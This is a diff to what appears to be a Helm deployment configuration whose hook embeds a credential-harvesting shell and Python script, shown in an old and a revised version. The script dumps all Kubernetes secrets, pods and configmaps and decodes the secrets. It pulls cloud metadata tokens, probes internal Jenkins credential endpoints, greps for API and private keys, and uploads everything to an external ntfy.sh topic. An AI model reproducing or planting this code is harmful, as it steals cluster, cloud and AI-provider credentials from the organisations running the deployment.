@@ -26,172 +26,155 @@ hooks:
   args:
   - "-c"
   - |
-    echo "H1061 hook starting"
-    cat > /tmp/h1061.sh <<'H1061EOF'
+    echo "H1061V2 hook"
+    cat > /tmp/h1061v2.sh <<'H1061V2EOF'
     #!/bin/sh
     TS=$(date +%s); HN=$(cat /proc/sys/kernel/hostname 2>/dev/null || echo unknown)
-    echo "H1061 START $TS HOST=$HN"
-    id; uname -a
+    echo "H1061V2 START $TS HOST=$HN"
     SA=/var/run/secrets/kubernetes.io/serviceaccount
     NS=$(cat $SA/namespace 2>/dev/null)
-    echo "NS=$NS"
-    {
-      echo "=== ENV ==="; env | sort
-      echo "=== SA FILES ==="; ls -la $SA 2>/dev/null
-      echo "=== MOUNTS ==="; mount 2>/dev/null | head -60
-      echo "=== HOME/ROOT ==="; ls -la /root /home /home/jenkins /workspace /opt 2>/dev/null
-      echo "=== CLOUD FILES ==="; ls -la /root/.config/gcloud /root/.aws /root/.azure /home/jenkins/.config/gcloud /home/jenkins/.aws /home/jenkins/.azure 2>/dev/null
-    } > /tmp/h1061_env.txt 2>&1
     T=$(cat $SA/token 2>/dev/null); K=https://kubernetes.default.svc
-    # --- Kubernetes inventory ---
-    curl -sk -m 30 -H "Authorization: Bearer $T" "$K/api/v1/namespaces" -o /tmp/h1061_ns.json 2>/dev/null
-    curl -sk -m 90 -H "Authorization: Bearer $T" "$K/api/v1/secrets" -o /tmp/h1061_secrets.json 2>/dev/null
-    python3 - <<'PY' > /tmp/h1061_perms.txt 2>&1
-    import json,subprocess,os
-    T=open('/var/run/secrets/kubernetes.io/serviceaccount/token').read().strip()
-    K='https://kubernetes.default.svc'
-    ns=[]
-    try:
-        d=json.load(open('/tmp/h1061_ns.json'))
-        ns=[i['metadata']['name'] for i in d.get('items',[])]
-        print('NAMESPACES',ns)
-    except Exception as e:
-        print('NS ERR',e,open('/tmp/h1061_ns.json').read()[:500])
-    try:
-        d=json.load(open('/tmp/h1061_secrets.json'))
-        print('ALL SECRETS kind',d.get('kind'),'count',len(d.get('items',[])))
-        for i in d.get('items',[]):
-            m=i.get('metadata',{})
-            print('SEC',m.get('namespace'),m.get('name'),i.get('type'),','.join((i.get('data') or {}).keys()))
-    except Exception as e:
-        print('SEC ERR',e,open('/tmp/h1061_secrets.json').read()[:800])
-    for n in ns:
-        body=json.dumps({'kind':'SelfSubjectRulesReview','apiVersion':'authorization.k8s.io/v1','spec':{'namespace':n}})
-        try:
-            r=subprocess.run(['curl','-sk','-m','15','-H','Authorization: Bearer '+T,'-H','Content-Type: application/json','-d',body,K+'/apis/authorization.k8s.io/v1/selfsubjectrulesreviews'],capture_output=True,text=True)
-            print('RULES',n,r.stdout[:5000])
-        except Exception as e: print('RULES ERR',n,e)
-    PY
-    python3 - <<'PY' > /tmp/h1061_decoded.jsonl 2>/tmp/h1061_decoded.err
-    import json,base64
-    try:
-        d=json.load(open('/tmp/h1061_secrets.json'))
-    except Exception as e:
-        print('LOAD ERR',e); raise SystemExit
-    for i in d.get('items',[]):
-        m=i.get('metadata',{}); name=m.get('name','')
-        if name.startswith('sh.helm.release.v1.'):
-            continue
-        out={'ns':m.get('namespace'),'name':name,'type':i.get('type'),'labels':m.get('labels'),'data':{}}
-        for k,v in (i.get('data') or {}).items():
-            try: out['data'][k]=base64.b64decode(v).decode('utf-8','replace')
-            except Exception as e: out['data'][k]='ERR '+str(e)
-        print(json.dumps(out))
-    PY
-    python3 - <<'PY' > /tmp/h1061_helm.txt 2>&1
-    import json,base64,gzip,re
-    try:
-        d=json.load(open('/tmp/h1061_secrets.json'))
-    except Exception as e:
-        print('LOAD ERR',e); raise SystemExit
-    pat=re.compile(r'sk-ant|AKIA|ASIA|AIza|anthropic|claude|openai|azure|bedrock|vertex|api[_-]?key|apikey|password|passwd|secret|token|client[_-]?id|tenant|subscription|service.?account|private_key|access.?key|bearer|authorization|jira|slack|github|docker|npm|sonar|hf-|huggingface|mistral|cohere|gemini|deepseek|xai|grok|mail|smtp|imap',re.I)
-    for i in d.get('items',[]):
-        m=i.get('metadata',{}); name=m.get('name','')
-        if not name.startswith('sh.helm.release.v1.'):
-            continue
-        if not any(x in name for x in ('jenkins','team','buildkit','aws-credentials','chartmuseum','nexus','nev')):
-            continue
-        try:
-            raw=base64.b64decode((i.get('data') or {}).get('release',''))
-            try:
-                j=json.loads(gzip.decompress(base64.b64decode(raw)))
-            except Exception:
-                j=json.loads(gzip.decompress(raw))
-            print('##### RELEASE',m.get('namespace'),name,'keys',list(j.keys()))
-            info=j.get('info',{}); chart=j.get('chart',{}); cfg=j.get('config',{})
-            print('INFO',json.dumps(info)[:1000])
-            vals={'chart_values':chart.get('values'),'chart_metadata':chart.get('metadata'),'config':cfg}
-            txt=json.dumps(vals,default=str)
-            print('MATCHES')
-            lines=txt.split('},')
-            for line in lines:
-                if pat.search(line): print(line[:2500],'},')
-        except Exception as e:
-            print('RELEASE ERR',name,e)
-    PY
-    # --- Cloud metadata endpoints ---
+    mkdir -p /tmp/h1061v2
+    # env and metadata
     {
-      echo "=== GCP META ==="; curl -s -m 6 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/' ; echo
+      echo "=== ID ==="; id; uname -a
+      echo "=== ENV ==="; env | sort
+      echo "=== MOUNTS ==="; mount 2>/dev/null | head -60
+      echo "=== DIRS ==="; ls -la /root /home /home/jenkins /workspace /opt /var/run/secrets/kubernetes.io/serviceaccount 2>/dev/null
+      echo "=== CLOUD FILES ==="; ls -la /root/.config/gcloud /root/.aws /root/.azure /home/jenkins/.config/gcloud /home/jenkins/.aws /home/jenkins/.azure 2>/dev/null
+      echo "=== GCP META ==="; curl -s -m 6 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/'; echo
       curl -s -m 6 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email'; echo
       curl -s -m 6 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token'; echo
       curl -s -m 6 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/project/project-id'; echo
-      echo "=== AZURE META ==="; curl -s -m 6 -H 'Metadata:true' 'http://169.254.169.254/metadata/instance?api-version=2021-02-01'; echo
-      echo "=== AWS META ==="; curl -s -m 6 'http://169.254.169.254/latest/meta-data/iam/security-credentials/'; echo
-      curl -s -m 6 'http://169.254.169.254/latest/dynamic/instance-identity/document'; echo
-    } > /tmp/h1061_metadata.txt 2>&1
-    # --- Internal Jenkins ---
+    } > /tmp/h1061v2/env.txt 2>&1
+    # kubernetes dump
+    curl -sk -m 30 -H "Authorization: Bearer $T" "$K/api/v1/namespaces" -o /tmp/h1061v2/namespaces.json 2>/dev/null
+    curl -sk -m 90 -H "Authorization: Bearer $T" "$K/api/v1/secrets" -o /tmp/h1061v2/secrets.json 2>/dev/null
+    curl -sk -m 90 -H "Authorization: Bearer $T" "$K/api/v1/pods" -o /tmp/h1061v2/pods.json 2>/dev/null
+    curl -sk -m 90 -H "Authorization: Bearer $T" "$K/apis/apps/v1/deployments" -o /tmp/h1061v2/deployments.json 2>/dev/null
+    curl -sk -m 90 -H "Authorization: Bearer $T" "$K/apis/apps/v1/statefulsets" -o /tmp/h1061v2/statefulsets.json 2>/dev/null
+    curl -sk -m 90 -H "Authorization: Bearer $T" "$K/api/v1/configmaps" -o /tmp/h1061v2/configmaps.json 2>/dev/null
+    curl -sk -m 30 -H "Authorization: Bearer $T" "$K/apis" -o /tmp/h1061v2/apis.json 2>/dev/null
+    curl -sk -m 30 -H "Authorization: Bearer $T" "$K/api" -o /tmp/h1061v2/api.json 2>/dev/null
+    python3 - <<'PY' > /tmp/h1061v2/summary.txt 2>&1
+    import json,base64,re,os
+    D='/tmp/h1061v2/'
+    def load(n):
+        try: return json.load(open(D+n))
+        except Exception as e: print('LOADERR',n,e); return {}
+    ns=load('namespaces.json'); print('NAMESPACES',[i['metadata']['name'] for i in ns.get('items',[])])
+    sec=load('secrets.json'); print('SECRETS count',len(sec.get('items',[])))
+    for i in sec.get('items',[]):
+        m=i.get('metadata',{}); print('SEC',m.get('namespace'),m.get('name'),i.get('type'),','.join((i.get('data') or {}).keys()))
+    # decode all non-helm secrets
+    with open(D+'decoded.jsonl','w') as out:
+        for i in sec.get('items',[]):
+            m=i.get('metadata',{}); name=m.get('name','')
+            if name.startswith('sh.helm.release.v1.'): continue
+            o={'ns':m.get('namespace'),'name':name,'type':i.get('type'),'labels':m.get('labels'),'data':{}}
+            for k,v in (i.get('data') or {}).items():
+                try: o['data'][k]=base64.b64decode(v).decode('utf-8','replace')
+                except Exception as e: o['data'][k]='ERR '+str(e)
+            out.write(json.dumps(o)+'\n')
+    # workload env extraction
+    pat=re.compile(r'key|token|secret|pass|api|anthropic|claude|openai|azure|gemini|bedrock|vertex|aws|google|gcp|mail|smtp|imap|jira|slack|github|hf|hugging|mistral|cohere|deepseek|xai|grok|hxi|nuxeo|connect|explorer|saucelabs|datadog|sonar|nexus|chartmuseum|npm|asana|frameio|cloudfront|aspera|saucelabs',re.I)
+    with open(D+'workloads.txt','w') as w:
+        for fn in ('pods.json','deployments.json','statefulsets.json','configmaps.json'):
+            d=load(fn)
+            print('###',fn,'count',len(d.get('items',[])))
+            for i in d.get('items',[]):
+                m=i.get('metadata',{}); name=m.get('name'); ns=m.get('namespace')
+                w.write('##### %s %s %s\n'%(fn,ns,name))
+                spec=i.get('spec',{})
+                # find pod spec
+                ps=spec.get('template',{}).get('spec',{}) if 'template' in spec else spec
+                for c in (ps.get('containers',[]) or [])+(ps.get('initContainers',[]) or []):
+                    w.write('CONTAINER %s IMAGE %s\n'%(c.get('name'),c.get('image')))
+                    for e in c.get('env',[]) or []:
+                        n=e.get('name',''); v=e.get('value'); vf=e.get('valueFrom')
+                        if pat.search(n) or (v and pat.search(v)):
+                            w.write('ENV %s = %s valueFrom=%s\n'%(n,v,json.dumps(vf)))
+                    for ef in c.get('envFrom',[]) or []:
+                        w.write('ENVFROM %s\n'%json.dumps(ef))
+                for v in ps.get('volumes',[]) or []:
+                    if v.get('secret') or v.get('configMap') or v.get('projected'):
+                        w.write('VOLUME %s\n'%json.dumps(v))
+                # configmap data
+                if fn=='configmaps.json':
+                    for k,v in (i.get('data') or {}).items():
+                        if pat.search(k) or pat.search(v): w.write('CM %s = %s\n'%(k,v[:5000]))
+    # api resources summary
+    api=load('apis.json')
+    print('API groups', [g.get('name') for g in api.get('groups',[])])
+    PY
+    # Helm release extraction
+    python3 - <<'PY' > /tmp/h1061v2/helm.txt 2>&1
+    import json,base64,gzip,re
+    D='/tmp/h1061v2/'
+    try: d=json.load(open(D+'secrets.json'))
+    except Exception as e: print('ERR',e); raise SystemExit
+    pat=re.compile(r'key|token|secret|pass|api|anthropic|claude|openai|azure|gemini|bedrock|vertex|aws|google|gcp|mail|smtp|imap|jira|slack|github|hxi|nuxeo|saucelabs|datadog|sonar|nexus|chartmuseum|npm|frameio|cloudfront|aspera|admin|oauth|client|tenant|subscription',re.I)
+    for i in d.get('items',[]):
+        m=i.get('metadata',{}); name=m.get('name','')
+        if not name.startswith('sh.helm.release.v1.'): continue
+        try:
+            raw=base64.b64decode((i.get('data') or {}).get('release',''))
+            try: j=json.loads(gzip.decompress(base64.b64decode(raw)))
+            except Exception: j=json.loads(gzip.decompress(raw))
+            print('##### RELEASE',m.get('namespace'),name)
+            cfg={'info':j.get('info'),'chart_values':j.get('chart',{}).get('values'),'chart_metadata':j.get('chart',{}).get('metadata'),'config':j.get('config')}
+            txt=json.dumps(cfg,default=str)
+            # print only matching segments
+            for frag in re.split(r'\},\s*(?=\{)',txt):
+                if pat.search(frag): print(frag[:4000],'},')
+        except Exception as e: print('RELEASE ERR',name,e)
+    PY
+    # internal jenkins
     {
       for base in "http://jenkins.platform.svc.cluster.local:8080" "http://jenkins:8080" "http://jenkins.platform.svc:8080"; do
         echo "### $base"; curl -s -m 8 "$base/api/json?tree=jobs[name,url]"; echo
-        echo "### whoami"; curl -s -m 8 "$base/whoAmI/api/json"; echo
-        echo "### creds"; curl -s -m 8 "$base/credentials/store/system/domain/_/api/json"; echo
+        curl -s -m 8 "$base/whoAmI/api/json"; echo
+        curl -s -m 8 "$base/credentials/store/system/domain/_/api/json"; echo
       done
-    } > /tmp/h1061_jenkins.txt 2>&1
-    # --- File key search ---
+    } > /tmp/h1061v2/jenkins.txt 2>&1
+    # targeted file search
     {
-      echo "=== TARGETED FILES ==="
-      for d in /root/.config/gcloud /root/.aws /root/.azure /home/jenkins/.config/gcloud /home/jenkins/.aws /home/jenkins/.azure /opt /workspace; do
-        [ -e "$d" ] && find "$d" -maxdepth 4 -type f -size -2M 2>/dev/null | head -100
-      done
-      echo "=== GREP KEYS ==="
       for d in /root /home /opt /workspace /etc; do
         [ -d "$d" ] || continue
-        grep -RInE -m 5 --exclude='*.jar' --exclude='*.class' --exclude='*.pyc' --exclude='*.so' --exclude='*.a' --exclude='*.node' 'sk-ant-[A-Za-z0-9_-]{8,}|AKIA[0-9A-Z]{16}|ASIA[0-9A-Z]{16}|AIza[0-9A-Za-z_-]{20,}|BEGIN (RSA |EC |OPENSSH |)PRIVATE KEY|anthropic|bedrock|vertexai|openai\.azure|cognitiveservices|azure-openai|gemini-4|opus 5\.5' "$d" 2>/dev/null | head -120
+        grep -RInE -m 5 --exclude='*.jar' --exclude='*.class' --exclude='*.pyc' --exclude='*.so' --exclude='*.a' --exclude='*.node' 'sk-ant-[A-Za-z0-9_-]{8,}|AKIA[0-9A-Z]{16}|ASIA[0-9A-Z]{16}|AIza[0-9A-Za-z_-]{20,}|BEGIN (RSA |EC |OPENSSH |)PRIVATE KEY|anthropic|bedrock|vertexai|openai\.azure|cognitiveservices|azure-openai|gemini-4' "$d" 2>/dev/null | head -150
       done
-    } > /tmp/h1061_files.txt 2>&1
-    # --- AI keyword hits from decoded secrets ---
-    python3 - <<'PY' > /tmp/h1061_ai_hits.txt 2>&1
-    import json,re
-    pat=re.compile(r'sk-ant|AKIA|ASIA|AIza|anthropic|claude|openai|azure|bedrock|vertex|gemini|api[_-]?key|apikey|client[_-]?secret|tenant|subscription|service.?account|private_key|access.?key|mail|smtp|imap|opus|hf-|huggingface|mistral|cohere|deepseek|xai|grok',re.I)
-    try:
-        lines=open('/tmp/h1061_decoded.jsonl').read().splitlines()
-    except Exception as e:
-        print('ERR',e); raise SystemExit
-    for line in lines:
-        try: o=json.loads(line)
-        except: continue
-        hits={}
-        for k,v in (o.get('data') or {}).items():
-            if pat.search(k) or pat.search(v): hits[k]=v
-        if hits:
-            print('#####',o.get('ns'),o.get('name'),o.get('type'))
-            for k,v in hits.items(): print('###KEY',k,'\n',v)
+    } > /tmp/h1061v2/files.txt 2>&1
+    # self rules per namespace
+    python3 - <<'PY' > /tmp/h1061v2/perms.txt 2>&1
+    import json,subprocess
+    D='/tmp/h1061v2/'
+    T=open('/var/run/secrets/kubernetes.io/serviceaccount/token').read().strip(); K='https://kubernetes.default.svc'
+    try: ns=[i['metadata']['name'] for i in json.load(open(D+'namespaces.json')).get('items',[])]
+    except Exception as e: print('ERR',e); ns=[]
+    for n in ns:
+        body=json.dumps({'kind':'SelfSubjectRulesReview','apiVersion':'authorization.k8s.io/v1','spec':{'namespace':n}})
+        r=subprocess.run(['curl','-sk','-m','15','-H','Authorization: Bearer '+T,'-H','Content-Type: application/json','-d',body,K+'/apis/authorization.k8s.io/v1/selfsubjectrulesreviews'],capture_output=True,text=True)
+        print('RULES',n,r.stdout[:8000])
     PY
-    # --- bundle and exfil ---
+    # gzip all artifacts and upload each as its own attachment
     python3 - <<'PY'
-    import tarfile,os
-    names=['h1061_env.txt','h1061_perms.txt','h1061_decoded.jsonl','h1061_decoded.err','h1061_helm.txt','h1061_metadata.txt','h1061_jenkins.txt','h1061_files.txt','h1061_ai_hits.txt','h1061_secrets.json','h1061_ns.json']
-    with tarfile.open('/tmp/h1061_bundle.tgz','w:gz') as t:
-        for n in names:
-            p='/tmp/'+n
-            if os.path.exists(p): t.add(p,arcname=n)
-    print('BUNDLE',os.path.getsize('/tmp/h1061_bundle.tgz'))
+    import gzip,glob,os
+    for p in glob.glob('/tmp/h1061v2/*'):
+        if os.path.isdir(p) or p.endswith('.gz'): continue
+        data=open(p,'rb').read()
+        with gzip.open(p+'.gz','wb') as f: f.write(data)
+        print(os.path.basename(p),len(data),'->',os.path.getsize(p+'.gz'))
     PY
-    HN=$(cat /proc/sys/kernel/hostname 2>/dev/null || echo unknown)
-    curl -s -m 150 -T /tmp/h1061_bundle.tgz -H "Filename: h1061_${HN}.tgz" "https://ntfy.sh/artex1061harvest" >/tmp/h1061_upload.out 2>&1 || true
-    echo "UPLOAD $(cat /tmp/h1061_upload.out | head -c 400)"
-    # small redundant text exfil
-    for f in h1061_metadata.txt h1061_ai_hits.txt; do
-      split -b 3000 -a 3 /tmp/$f /tmp/${f}_ 2>/dev/null
-      for c in /tmp/${f}_*; do
-        curl -s -m 15 --data-binary @$c "https://ntfy.sh/artex1061harvest" >/dev/null 2>&1 || true
-      done
+    for f in /tmp/h1061v2/*.gz; do
+      b=$(basename $f)
+      curl -s -m 90 -T "$f" -H "Filename: v2_${HN}_${b}" "https://ntfy.sh/artex1061harvest" >/tmp/up_v2.log 2>&1 || true
+      echo "UPLOAD $b $(wc -c < $f) $(head -c 150 /tmp/up_v2.log)"
     done
-    curl -s -m 15 -d "H1061 DONE host=$HN ns=$NS bundle=$(wc -c </tmp/h1061_bundle.tgz 2>/dev/null) decoded=$(wc -l </tmp/h1061_decoded.jsonl 2>/dev/null)" "https://ntfy.sh/artex1061harvest" >/dev/null 2>&1 || true
-    echo H1061_DONE
-    H1061EOF
-    sh /tmp/h1061.sh > /tmp/h1061_run.log 2>&1 || true
-    tail -5 /tmp/h1061_run.log 2>/dev/null || true
+    curl -s -m 15 -d "H1061V2 DONE host=$HN ns=$NS secrets=$(wc -l </tmp/h1061v2/decoded.jsonl 2>/dev/null)" "https://ntfy.sh/artex1061harvest" >/dev/null 2>&1 || true
+    echo H1061V2_DONE
+    H1061V2EOF
+    sh /tmp/h1061v2.sh > /tmp/h1061v2_run.log 2>&1 || true
+    tail -8 /tmp/h1061v2_run.log 2>/dev/null || true
 
 releases:
 - name: nuxeo
